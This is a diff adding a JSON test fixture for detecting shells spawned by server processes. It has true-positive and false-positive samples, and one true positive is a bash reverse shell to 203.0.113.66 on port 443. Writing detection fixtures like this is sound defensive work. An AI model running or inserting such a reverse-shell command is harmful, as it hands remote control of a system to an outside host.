@@ -1,0 +1,26 @@
+{
+  "tp": [
+    {
+      "ParentImage": "/usr/sbin/php-fpm",
+      "Image": "/bin/sh",
+      "CommandLine": "sh -c id; uname -a"
+    },
+    {
+      "ParentImage": "/opt/app/jdk/bin/java",
+      "Image": "/bin/bash",
+      "CommandLine": "bash -i >& /dev/tcp/203.0.113.66/443 0>&1"
+    }
+  ],
+  "fp": [
+    {
+      "ParentImage": "/usr/sbin/apache2",
+      "Image": "/bin/sh",
+      "CommandLine": "sh -c /usr/sbin/logrotate /etc/logrotate.d/apache2"
+    },
+    {
+      "ParentImage": "/usr/sbin/sshd",
+      "Image": "/bin/bash",
+      "CommandLine": "-bash"
+    }
+  ]
+}
